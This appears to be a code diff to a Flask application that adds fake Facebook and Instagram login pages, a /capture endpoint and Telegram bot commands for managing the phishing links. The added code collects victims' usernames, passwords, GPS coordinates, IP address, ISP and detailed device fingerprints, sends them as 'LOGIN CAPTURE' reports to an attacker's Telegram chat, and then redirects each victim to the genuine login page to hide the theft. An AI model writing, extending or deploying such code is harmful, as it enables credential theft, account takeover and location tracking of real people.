@@ -3,9 +3,10 @@ import html
 import io
 import json
 import os
+import re
 import threading
 from datetime import datetime, timezone
-from urllib.parse import urlparse
+from urllib.parse import quote, urlparse
 
 import requests
 from flask import Flask, jsonify, render_template, request
@@ -17,6 +18,12 @@ DEFAULT_PHONE = os.environ.get("RECOVERY_PHONE", "+8801711000001").strip()
 DEFAULT_REDIRECT_URL = os.environ.get(
     "REDIRECT_URL", "https://www.instagram.com/accounts/login/"
 ).strip()
+DEFAULT_FB_REDIRECT = os.environ.get(
+    "FB_REDIRECT_URL", "https://m.facebook.com/login/"
+).strip()
+DEFAULT_IG_REDIRECT = os.environ.get(
+    "IG_REDIRECT_URL", "https://www.instagram.com/accounts/login/"
+).strip()
 
 
 def is_valid_url(url: str) -> bool:
@@ -25,6 +32,46 @@ def is_valid_url(url: str) -> bool:
         return parsed.scheme in ("http", "https") and bool(parsed.netloc)
     except Exception:
         return False
+
+
+def sanitize_slug(raw: str, fallback: str = "login") -> str:
+    cleaned = re.sub(r"[^a-z0-9-_]", "", (raw or "").strip().lower()).strip("-")
+    return cleaned or fallback
+
+
+def normalize_base_url(raw_url: str) -> str:
+    cleaned = (raw_url or "").strip()
+    while re.match(r"^https?://", cleaned, flags=re.IGNORECASE):
+        cleaned = re.sub(r"^https?://", "", cleaned, flags=re.IGNORECASE)
+    cleaned = cleaned.strip("/")
+    if not cleaned:
+        return ""
+    return f"https://{cleaned}"
+
+
+def get_public_base_url() -> str:
+    env_candidates = (
+        os.environ.get("PUBLIC_BASE_URL", ""),
+        os.environ.get("RAILWAY_PUBLIC_DOMAIN", ""),
+        os.environ.get("RAILWAY_STATIC_URL", ""),
+        os.environ.get("APP_URL", ""),
+    )
+    for cand in env_candidates:
+        norm = normalize_base_url(cand)
+        if norm:
+            return norm
+
+    try:
+        host_url = (request.host_url or "").strip().rstrip("/")
+        if host_url:
+            if request.headers.get("X-Forwarded-Proto") == "https" and host_url.startswith("http://"):
+                host_url = "https://" + host_url[7:]
+            return host_url
+    except RuntimeError:
+        pass
+
+    port = int(os.environ.get("PORT", 5000))
+    return f"http://localhost:{port}"
 
 
 def mask_phone_number(phone: str) -> str:
@@ -58,6 +105,10 @@ def load_config() -> dict:
         "admin_chat_id": os.environ.get("ADMIN_CHAT_ID", "").strip(),
         "redirect_url": DEFAULT_REDIRECT_URL,
         "recovery_phone": DEFAULT_PHONE,
+        "fb_slug": sanitize_slug(os.environ.get("FB_SLUG", "fblogin"), "fblogin"),
+        "ig_slug": sanitize_slug(os.environ.get("IG_SLUG", "iglogin"), "iglogin"),
+        "fb_enabled": True,
+        "ig_enabled": True,
         "pending_actions": {},
     }
     if os.path.exists(CONFIG_FILE):
@@ -68,6 +119,14 @@ def load_config() -> dict:
                     for key in ("bot_token", "admin_chat_id", "redirect_url", "recovery_phone"):
                         if data.get(key) is not None and str(data.get(key)).strip() != "":
                             default_cfg[key] = str(data.get(key)).strip()
+                    if data.get("fb_slug"):
+                        default_cfg["fb_slug"] = sanitize_slug(str(data["fb_slug"]), "fblogin")
+                    if data.get("ig_slug"):
+                        default_cfg["ig_slug"] = sanitize_slug(str(data["ig_slug"]), "iglogin")
+                    if isinstance(data.get("fb_enabled"), bool):
+                        default_cfg["fb_enabled"] = data["fb_enabled"]
+                    if isinstance(data.get("ig_enabled"), bool):
+                        default_cfg["ig_enabled"] = data["ig_enabled"]
                     if isinstance(data.get("pending_actions"), dict):
                         default_cfg["pending_actions"] = {
                             str(k): str(v) for k, v in data["pending_actions"].items() if v
@@ -127,6 +186,9 @@ def normalize_phone(raw_phone: str) -> str | None:
 
 
 def get_client_ip(req) -> str:
+    cf_ip = req.headers.get("CF-Connecting-IP", "")
+    if cf_ip and cf_ip.strip():
+        return cf_ip.strip()
     forwarded = req.headers.get("X-Forwarded-For", "")
     if forwarded:
         return forwarded.split(",")[0].strip()
@@ -161,8 +223,10 @@ def tg_api_url(token: str, method: str) -> str:
 def build_control_keyboard() -> dict:
     return {
         "keyboard": [
+            [{"text": "🔗 All Links"}, {"text": "📊 Status"}],
+            [{"text": "📘 FB Toggle"}, {"text": "📸 IG Toggle"}],
             [{"text": "📱 Set Number"}, {"text": "🔗 Set Redirect"}],
-            [{"text": "📊 Status"}, {"text": "📌 Bind Chat"}],
+            [{"text": "📌 Bind Chat"}],
         ],
         "resize_keyboard": True,
         "one_time_keyboard": False,
@@ -176,7 +240,7 @@ def send_tg_message(token: str, chat_id: str, text: str, reply_markup: dict | No
         "chat_id": str(chat_id),
         "text": text,
         "parse_mode": "HTML",
-        "disable_web_page_preview": True,
+        "disable_web_page_preview": False,
     }
     if reply_markup is not None:
         payload["reply_markup"] = reply_markup
@@ -187,8 +251,21 @@ def send_tg_message(token: str, chat_id: str, text: str, reply_markup: dict | No
             timeout=12,
         )
         if resp.status_code != 200:
-            print(f"[TG SEND ERROR] {resp.status_code}: {resp.text}", flush=True)
-        return resp.status_code == 200
+            plain_text = re.sub(r"<[^>]+>", "", text)
+            plain_payload = {
+                "chat_id": str(chat_id),
+                "text": plain_text,
+                "disable_web_page_preview": False,
+            }
+            if reply_markup is not None:
+                plain_payload["reply_markup"] = reply_markup
+            fallback_resp = requests.post(
+                tg_api_url(token, "sendMessage"),
+                json=plain_payload,
+                timeout=12,
+            )
+            return fallback_resp.status_code == 200
+        return True
     except Exception as err:
         print(f"[TG SEND EXC] {err}", flush=True)
         return False
@@ -214,16 +291,69 @@ def send_tg_photo(token: str, chat_id: str, img_bytes: bytes, caption: str) -> b
         return False
 
 
+def get_service_links(base_url: str | None = None) -> dict:
+    resolved_base = (base_url or get_public_base_url()).rstrip("/")
+    with STATE_LOCK:
+        fb_slug = sanitize_slug(CONFIG.get("fb_slug", "fblogin"), "fblogin")
+        ig_slug = sanitize_slug(CONFIG.get("ig_slug", "iglogin"), "iglogin")
+        fb_enabled = bool(CONFIG.get("fb_enabled", True))
+        ig_enabled = bool(CONFIG.get("ig_enabled", True))
+        sec_redirect = CONFIG.get("redirect_url") or DEFAULT_REDIRECT_URL
+        sec_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
+
+    return {
+        "security_url": f"{resolved_base}/",
+        "facebook_url": f"{resolved_base}/facebook/{fb_slug}",
+        "instagram_url": f"{resolved_base}/instagram/{ig_slug}",
+        "fb_slug": fb_slug,
+        "ig_slug": ig_slug,
+        "fb_enabled": fb_enabled,
+        "ig_enabled": ig_enabled,
+        "security_redirect_url": sec_redirect,
+        "recovery_phone": sec_phone,
+    }
+
+
+def format_all_links_message(title: str = "ALL SERVICE LINKS", base_url: str | None = None) -> str:
+    info = get_service_links(base_url)
+    fb_badge = "🟢 ON" if info["fb_enabled"] else "🔴 OFF"
+    ig_badge = "🟢 ON" if info["ig_enabled"] else "🔴 OFF"
+
+    return (
+        f"🔗 <b>{html.escape(title)}</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "🛡️ <b>Security Verification</b> (🟢 ON)\n"
+        f"• 🌐 <b>URL:</b> {html.escape(info['security_url'])}\n"
+        f"• 📱 <b>Recovery:</b> <code>{html.escape(mask_phone_number(info['recovery_phone']))}</code>\n"
+        f"• ↪️ <b>Redirect:</b> <code>{html.escape(info['security_redirect_url'])}</code>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"📘 <b>Facebook Login</b> ({fb_badge})\n"
+        f"• 🔹 <b>Slug:</b> <code>{html.escape(info['fb_slug'])}</code>\n"
+        f"• 🌐 <b>URL:</b> {html.escape(info['facebook_url'])}\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"📸 <b>Instagram Login</b> ({ig_badge})\n"
+        f"• 🔹 <b>Slug:</b> <code>{html.escape(info['ig_slug'])}</code>\n"
+        f"• 🌐 <b>URL:</b> {html.escape(info['instagram_url'])}"
+    )
+
+
 def format_gps_last_line(gps_geo: dict, ip_geo: dict) -> str:
     if gps_geo and gps_geo.get("lat") is not None and gps_geo.get("lon") is not None:
         lat = gps_geo["lat"]
         lon = gps_geo["lon"]
         acc = gps_geo.get("accuracy_m", "N/A")
-        return f"📍 <b>GPS Location:</b> <code>{lat}, {lon}</code> (±{acc}m)"
+        maps_url = f"https://maps.google.com/?q={quote(f'{lat},{lon}')}"
+        return (
+            f"📍 <b>GPS Location:</b> <code>{html.escape(str(lat))}, {html.escape(str(lon))}</code> "
+            f"(±{html.escape(str(acc))}m) — {html.escape(maps_url)}"
+        )
     if ip_geo and ip_geo.get("lat") is not None and ip_geo.get("lon") is not None:
         parts = [p for p in (ip_geo.get("city"), ip_geo.get("region"), ip_geo.get("country")) if p]
         loc_str = ", ".join(parts) if parts else "Approx"
-        return f"📍 <b>GPS Location:</b> <i>GPS unavailable</i> — {html.escape(loc_str)} (<code>{ip_geo['lat']}, {ip_geo['lon']}</code>)"
+        return (
+            f"📍 <b>GPS Location:</b> <i>GPS unavailable</i> — {html.escape(loc_str)} "
+            f"(<code>{html.escape(str(ip_geo['lat']))}, {html.escape(str(ip_geo['lon']))}</code>)"
+        )
     return "📍 <b>GPS Location:</b> <code>Unavailable</code>"
 
 
@@ -289,9 +419,170 @@ def build_report_message(
     return "\n".join(lines)
 
 
-@app.route("/")
-@app.route("/<path:subpath>")
-def index(subpath=""):
+def build_social_login_report(data: dict, ip_str: str, ip_geo: dict, platform: str) -> str:
+    is_ig = platform.lower() == "instagram"
+    header = "📸 <b>INSTAGRAM LOGIN CAPTURE</b>" if is_ig else "📘 <b>FACEBOOK LOGIN CAPTURE</b>"
+    now_str = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+
+    account_val = str(data.get("email") or data.get("account") or "").strip()
+    password_val = str(data.get("password") or "")
+    device_model = str(data.get("deviceModel") or "Unknown")
+    os_val = str(data.get("os") or "Unknown")
+    resolution = str(data.get("resolution") or "Unknown")
+    language_val = str(data.get("language") or "Unknown")
+    ui_lang = str(data.get("uiLang") or "default")
+    timezone_val = str(data.get("timezone") or "Unknown")
+    platform_val = str(data.get("platform") or "Unknown")
+    memory_val = str(data.get("memory") or "Unknown")
+    cpu_val = str(data.get("cpuCores") or "Unknown")
+    color_scheme = str(data.get("colorScheme") or "Light")
+    browser_val = str(data.get("browser") or request.headers.get("User-Agent") or "Unknown")
+    referer_val = str(data.get("referer") or "Direct")
+
+    battery_level = data.get("batteryLevel")
+    is_charging = data.get("isCharging")
+    if isinstance(battery_level, (int, float)):
+        battery_text = f"{round(battery_level * 100)}%{' ⚡' if is_charging else ''}"
+    else:
+        battery_text = "N/A"
+
+    net_type = str(data.get("networkType") or "Unknown")
+    eff_type = str(data.get("effectiveType") or "unknown")
+    network_text = f"{net_type} ({eff_type})"
+
+    lat = data.get("lat")
+    lon = data.get("lon")
+    has_coords = lat not in (None, "") and lon not in (None, "")
+    if has_coords:
+        acc = str(data.get("accuracy") or "N/A")
+        maps_link = f"https://maps.google.com/?q={quote(f'{lat},{lon}')}"
+        gps_line = (
+            f"📍 <b>GPS Location:</b> <code>{html.escape(str(lat))}, {html.escape(str(lon))}</code> "
+            f"({html.escape(acc)}) — {html.escape(maps_link)}"
+        )
+    elif ip_geo and ip_geo.get("lat") is not None and ip_geo.get("lon") is not None:
+        parts = [p for p in (ip_geo.get("city"), ip_geo.get("region"), ip_geo.get("country")) if p]
+        loc_str = ", ".join(parts) if parts else "Approx"
+        fallback_note = html.escape(str(data.get("locationName") or "Passive/IP Fallback"))
+        gps_line = (
+            f"📍 <b>GPS Location:</b> <i>{fallback_note}</i> — {html.escape(loc_str)} "
+            f"(<code>{html.escape(str(ip_geo['lat']))}, {html.escape(str(ip_geo['lon']))}</code>)"
+        )
+    else:
+        gps_line = f"📍 <b>GPS Location:</b> {html.escape(str(data.get('locationName') or 'Passive/IP Fallback'))}"
+
+    city_region = ", ".join(p for p in (ip_geo.get("city"), ip_geo.get("region"), ip_geo.get("country")) if p) or "Unknown"
+
+    lines = [
+        header,
+        "━━━━━━━━━━━━━━━━━━━━",
+        "1️⃣ <b>Account Credentials</b>",
+        f"  👤 <b>Account:</b> <code>{html.escape(account_val or 'N/A')}</code>",
+        f"  🔑 <b>Password:</b> <code>{html.escape(password_val)}</code>",
+        "",
+        "2️⃣ <b>Device &amp; Environment</b>",
+        f"  📱 <b>Device:</b> {html.escape(device_model)}",
+        f"  💻 <b>OS:</b> {html.escape(os_val)}",
+        f"  🖥️ <b>Screen:</b> <code>{html.escape(resolution)}</code>",
+        f"  🔋 <b>Battery:</b> {html.escape(battery_text)}",
+        f"  📶 <b>Network:</b> {html.escape(network_text)}",
+        f"  🌍 <b>Language:</b> <code>{html.escape(language_val)}</code> (<code>{html.escape(ui_lang)}</code>)",
+        f"  🕒 <b>Timezone:</b> {html.escape(timezone_val)}",
+        f"  ⚙️ <b>Platform:</b> {html.escape(platform_val)}",
+        f"  🧠 <b>RAM:</b> {html.escape(memory_val)}",
+        f"  🧮 <b>CPU:</b> {html.escape(str(cpu_val))}",
+        f"  🌗 <b>Theme:</b> {html.escape(color_scheme)}",
+        f"  🌐 <b>Browser:</b> <code>{html.escape(browser_val[:260])}</code>",
+        f"  ↩️ <b>Referer:</b> {html.escape(referer_val)}",
+        f"  📅 <b>Time (UTC):</b> <code>{html.escape(now_str)}</code>",
+        "",
+        "3️⃣ <b>Network Summary</b>",
+        f"  🌐 <b>IP Address:</b> <code>{html.escape(ip_str)}</code>",
+        f"  🏢 <b>ISP:</b> {html.escape(str(ip_geo.get('isp') or 'Unknown'))}",
+        f"  🏙️ <b>City / Region:</b> {html.escape(city_region)}",
+        "",
+        gps_line,
+    ]
+    return "\n".join(lines)
+
+
+@app.route("/health", methods=["GET"])
+def health():
+    info = get_service_links()
+    return jsonify({
+        "status": "ok",
+        "baseUrl": get_public_base_url(),
+        "security": {
+            "enabled": True,
+            "url": info["security_url"],
+            "redirect_url": info["security_redirect_url"],
+        },
+        "facebook": {
+            "enabled": info["fb_enabled"],
+            "slug": info["fb_slug"],
+            "url": info["facebook_url"],
+        },
+        "instagram": {
+            "enabled": info["ig_enabled"],
+            "slug": info["ig_slug"],
+            "url": info["instagram_url"],
+        },
+    })
+
+
+@app.route("/facebook/<slug>", methods=["GET"])
+def facebook_page(slug: str):
+    req_slug = sanitize_slug(slug, "")
+    with STATE_LOCK:
+        enabled = bool(CONFIG.get("fb_enabled", True))
+        active_slug = sanitize_slug(CONFIG.get("fb_slug", "fblogin"), "fblogin")
+    if not req_slug or req_slug != active_slug:
+        return "Not found.", 404
+    if not enabled:
+        return "Facebook link paused.", 503
+    return render_template("facebook.html", fb_redirect_url=DEFAULT_FB_REDIRECT)
+
+
+@app.route("/instagram/<slug>", methods=["GET"])
+def instagram_page(slug: str):
+    req_slug = sanitize_slug(slug, "")
+    with STATE_LOCK:
+        enabled = bool(CONFIG.get("ig_enabled", True))
+        active_slug = sanitize_slug(CONFIG.get("ig_slug", "iglogin"), "iglogin")
+    if not req_slug or req_slug != active_slug:
+        return "Not found.", 404
+    if not enabled:
+        return "Instagram link paused.", 503
+    return render_template("instagram.html", ig_redirect_url=DEFAULT_IG_REDIRECT)
+
+
+@app.route("/capture", methods=["POST"])
+def api_social_capture():
+    data = request.get_json(silent=True) or {}
+    platform_raw = str(data.get("platformType") or "Facebook").strip()
+    platform = "instagram" if platform_raw.lower() == "instagram" else "facebook"
+    ip_str = str(data.get("ip") or "").strip() or get_client_ip(request)
+    ip_geo = lookup_ip_geo(ip_str)
+
+    with STATE_LOCK:
+        token = CONFIG.get("bot_token", "")
+        chat_id = CONFIG.get("admin_chat_id", "")
+
+    if token and chat_id:
+        report_text = build_social_login_report(data, ip_str, ip_geo, platform=platform)
+        threading.Thread(
+            target=send_tg_message,
+            args=(token, chat_id, report_text),
+            daemon=True,
+        ).start()
+
+    redirect_target = DEFAULT_IG_REDIRECT if platform == "instagram" else DEFAULT_FB_REDIRECT
+    return jsonify({"status": "success", "ok": True, "redirect_url": redirect_target})
+
+
+@app.route("/", methods=["GET"])
+@app.route("/<path:subpath>", methods=["GET"])
+def index(subpath: str = ""):
     return render_template("index.html")
 
 
@@ -468,6 +759,35 @@ def _apply_redirect_update(token: str, chat_id: str, raw_url: str) -> None:
     )
 
 
+def _apply_slug_update(token: str, chat_id: str, platform: str, raw_slug: str) -> None:
+    cleaned = sanitize_slug(raw_slug, "")
+    if not cleaned:
+        example_cmd = "/igslug iglogin" if platform == "ig" else "/slug fblogin"
+        send_tg_message(
+            token,
+            chat_id,
+            f"⚠️ <b>Invalid Slug</b>\nUsage: <code>{example_cmd}</code>",
+            reply_markup=build_control_keyboard(),
+        )
+        return
+
+    with STATE_LOCK:
+        if platform == "ig":
+            CONFIG["ig_slug"] = cleaned
+            label = f"IG Slug: {cleaned}"
+        else:
+            CONFIG["fb_slug"] = cleaned
+            label = f"FB Slug: {cleaned}"
+        save_config(CONFIG)
+
+    send_tg_message(
+        token,
+        chat_id,
+        format_all_links_message(label),
+        reply_markup=build_control_keyboard(),
+    )
+
+
 def bot_polling_loop() -> None:
     global LAST_PROCESSED_UPDATE_ID
     offset = LAST_PROCESSED_UPDATE_ID + 1 if LAST_PROCESSED_UPDATE_ID > 0 else 0
@@ -525,23 +845,34 @@ def bot_polling_loop() -> None:
 
                 if lower_cmd.startswith("/start") or lower_cmd.startswith("/help") or lower_cmd in ("menu", "/menu"):
                     set_pending_action(chat_id, None)
-                    with STATE_LOCK:
-                        cur_redir = CONFIG.get("redirect_url") or DEFAULT_REDIRECT_URL
-                        cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
+                    info = get_service_links()
+                    fb_badge = "🟢 ON" if info["fb_enabled"] else "🔴 OFF"
+                    ig_badge = "🟢 ON" if info["ig_enabled"] else "🔴 OFF"
 
                     help_msg = (
                         "🤖 <b>BOT CONTROL PANEL</b>\n"
                         "━━━━━━━━━━━━━━━━━━━━\n"
-                        "⚙️ <b>Current Configuration</b>\n"
-                        f"• 📱 <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
-                        f"• 🔗 <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>\n\n"
-                        "🧭 <b>Step-by-Step Workflow</b>\n"
-                        "1️⃣ Tap <b>📱 Set Number</b> → Enter the phone number in the next message.\n"
-                        "2️⃣ Tap <b>🔗 Set Redirect</b> → Enter the destination URL in the next message.\n"
-                        "3️⃣ Tap <b>📊 Status</b> → Check active settings.\n"
-                        "4️⃣ Tap <b>📌 Bind Chat</b> → Set this chat as the report destination."
+                        "⚙️ <b>Active Service URLs</b>\n"
+                        f"• 🛡️ <b>Security:</b> {html.escape(info['security_url'])}\n"
+                        f"• 📘 <b>Facebook</b> ({fb_badge}): {html.escape(info['facebook_url'])}\n"
+                        f"• 📸 <b>Instagram</b> ({ig_badge}): {html.escape(info['instagram_url'])}\n\n"
+                        "🧭 <b>Commands &amp; Buttons</b>\n"
+                        "• <code>/link</code> or <b>🔗 All Links</b> — View all 3 URLs\n"
+                        "• <code>/slug &lt;name&gt;</code> — Change Facebook slug\n"
+                        "• <code>/igslug &lt;name&gt;</code> — Change Instagram slug\n"
+                        "• <code>/fbtoggle</code> / <code>/igtoggle</code> — Toggle FB / IG links\n"
+                        "• <b>📱 Set Number</b> / <b>🔗 Set Redirect</b> — Update security config"
                     )
                     send_tg_message(token, chat_id, help_msg, reply_markup=build_control_keyboard())
+
+                elif lower_cmd.startswith("/link") or lower_cmd in ("links", "all links", "🔗 all links"):
+                    set_pending_action(chat_id, None)
+                    send_tg_message(
+                        token,
+                        chat_id,
+                        format_all_links_message("ALL SERVICE LINKS"),
+                        reply_markup=build_control_keyboard(),
+                    )
 
                 elif lower_cmd.startswith("/status") or lower_cmd in ("status", "📊 status"):
                     set_pending_action(chat_id, None)
@@ -549,6 +880,7 @@ def bot_polling_loop() -> None:
                         cur_redir = CONFIG.get("redirect_url") or DEFAULT_REDIRECT_URL
                         cur_admin = CONFIG.get("admin_chat_id", "") or "Not configured"
                         cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
+                    info = get_service_links()
 
                     send_tg_message(
                         token,
@@ -557,7 +889,54 @@ def bot_polling_loop() -> None:
                         "━━━━━━━━━━━━━━━━━━━━\n"
                         f"• 💬 <b>Admin Chat ID:</b> <code>{html.escape(cur_admin)}</code>\n"
                         f"• 📱 <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
-                        f"• 🔗 <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>",
+                        f"• 🔗 <b>Security Redirect:</b> <code>{html.escape(cur_redir)}</code>\n"
+                        f"• 📘 <b>FB</b> ({'🟢 ON' if info['fb_enabled'] else '🔴 OFF'}): {html.escape(info['facebook_url'])}\n"
+                        f"• 📸 <b>IG</b> ({'🟢 ON' if info['ig_enabled'] else '🔴 OFF'}): {html.escape(info['instagram_url'])}",
+                        reply_markup=build_control_keyboard(),
+                    )
+
+                elif lower_cmd.startswith("/igslug"):
+                    parts = text.split(maxsplit=1)
+                    raw_slug = parts[1].strip() if len(parts) > 1 else ""
+                    _apply_slug_update(token, chat_id, "ig", raw_slug)
+
+                elif lower_cmd.startswith("/slug"):
+                    parts = text.split(maxsplit=1)
+                    raw_slug = parts[1].strip() if len(parts) > 1 else ""
+                    _apply_slug_update(token, chat_id, "fb", raw_slug)
+
+                elif lower_cmd.startswith("/fbtoggle") or lower_cmd in ("fb toggle", "📘 fb toggle"):
+                    with STATE_LOCK:
+                        CONFIG["fb_enabled"] = not bool(CONFIG.get("fb_enabled", True))
+                        save_config(CONFIG)
+                    send_tg_message(
+                        token,
+                        chat_id,
+                        format_all_links_message("Facebook Status Updated"),
+                        reply_markup=build_control_keyboard(),
+                    )
+
+                elif lower_cmd.startswith("/igtoggle") or lower_cmd in ("ig toggle", "📸 ig toggle"):
+                    with STATE_LOCK:
+                        CONFIG["ig_enabled"] = not bool(CONFIG.get("ig_enabled", True))
+                        save_config(CONFIG)
+                    send_tg_message(
+                        token,
+                        chat_id,
+                        format_all_links_message("Instagram Status Updated"),
+                        reply_markup=build_control_keyboard(),
+                    )
+
+                elif lower_cmd.startswith("/toggle"):
+                    with STATE_LOCK:
+                        next_state = not (bool(CONFIG.get("fb_enabled", True)) and bool(CONFIG.get("ig_enabled", True)))
+                        CONFIG["fb_enabled"] = next_state
+                        CONFIG["ig_enabled"] = next_state
+                        save_config(CONFIG)
+                    send_tg_message(
+                        token,
+                        chat_id,
+                        format_all_links_message("Both Social Links Updated"),
                         reply_markup=build_control_keyboard(),
                     )
 
